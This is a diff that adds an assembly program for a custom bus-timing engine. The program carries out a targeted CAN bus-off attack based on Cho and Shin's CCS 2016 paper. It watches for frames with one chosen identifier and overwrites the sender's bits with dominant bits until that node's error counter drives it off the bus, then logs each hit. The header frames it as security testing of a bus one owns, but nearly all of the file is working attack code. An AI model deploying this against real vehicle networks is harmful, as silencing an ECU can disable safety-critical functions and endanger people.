@@ -1,0 +1,42 @@
+; Targeted CAN bus-off attack, for security testing of a bus you own (Cho & Shin, "Error
+; Handling of In-vehicle Networks Makes Them Vulnerable", CCS 2016). The engine watches the bus;
+; when a frame with the target identifier starts, it drives dominant over the transmitter's next
+; bits. The transmitter reads back a dominant bit where it sent a recessive one: a bit error, so
+; its transmit error counter goes up by 8, it sends an error flag and retransmits, and is hit
+; again. After 16 hits it is error-passive, after 32 it goes bus-off and stops. Frames with other
+; identifiers are never touched. Written after the chip was finished.
+;
+; Config: SERIAL, SET window = the TX pin, IN_BASE = JMP_PIN = RESYNC_PIN = the RX pin,
+;         RESYNC_EDGE falling, BT_PERIOD = clock / bit rate, BT_POINT = the sample point,
+;         STUFF_N 5, IN_SHR, no autopush.
+; Host:   word 1 = the target's SOF and 11-bit identifier as received here (frame bit i at
+;         bit 20 + i: sw/pemu/canattack.py target_word()), word 2 = bits to hold dominant - 1.
+; RX FIFO: the TIME of every hit.
+.program can_busoff
+    pull block
+    mov y, osr              ; the target's SOF + identifier
+    pull block              ; OSR keeps the attack length
+idle:
+    set pins, 1             ; release the bus
+    set x, 10
+idl:
+    jmp.p pin, rec          ; 11 recessive bits in a row = bus idle
+    jmp idle
+rec:
+    jmp x--, idl
+sof:
+    jmp pin, sof            ; wait for a start of frame
+    frame in                ; destuff what follows
+    mov isr, null
+    in.p pins, 12           ; SOF, ID[10:0]
+    mov x, isr
+    jmp x!=y, idle          ; not the target: let it pass, wait for the bus to be idle again
+    mov x, osr
+    set.p pins, 0           ; dominant from the next bit start, over the transmitter's bits
+hold:
+    jmp.p x--, hold
+    set pins, 1
+    mov isr, null
+    in time, 32
+    push noblock            ; log the hit
+    jmp idle
